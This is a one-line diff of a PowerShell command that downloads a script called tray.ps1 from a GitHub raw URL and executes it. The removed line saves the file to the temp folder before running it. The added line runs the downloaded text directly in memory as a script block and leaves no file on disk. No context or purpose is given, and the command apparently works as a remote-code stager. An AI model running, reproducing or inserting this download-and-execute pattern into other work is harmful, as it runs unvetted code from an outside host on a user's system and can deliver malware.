@@ -1,1 +1,1 @@
-$u='https://raw.githubusercontent.com/shansnow89/tls/refs/heads/main/tray.ps1';$p="$env:TEMP\tray.ps1";try{Invoke-WebRequest $u -OutFile $p -UseBasicParsing -ErrorAction Stop;if((Get-Item $p).Length -gt 0){& $p}else{throw 'Empty download'}}catch{Write-Error $_}
+$ErrorActionPreference='Stop';$u='https://raw.githubusercontent.com/shansnow89/tls/refs/heads/main/tray.ps1';try{$s=(Invoke-WebRequest -Uri $u -UseBasicParsing -ErrorAction Stop).Content;if(!$s){throw 'Empty script'};& ([scriptblock]::Create($s))}catch{Write-Error $_}
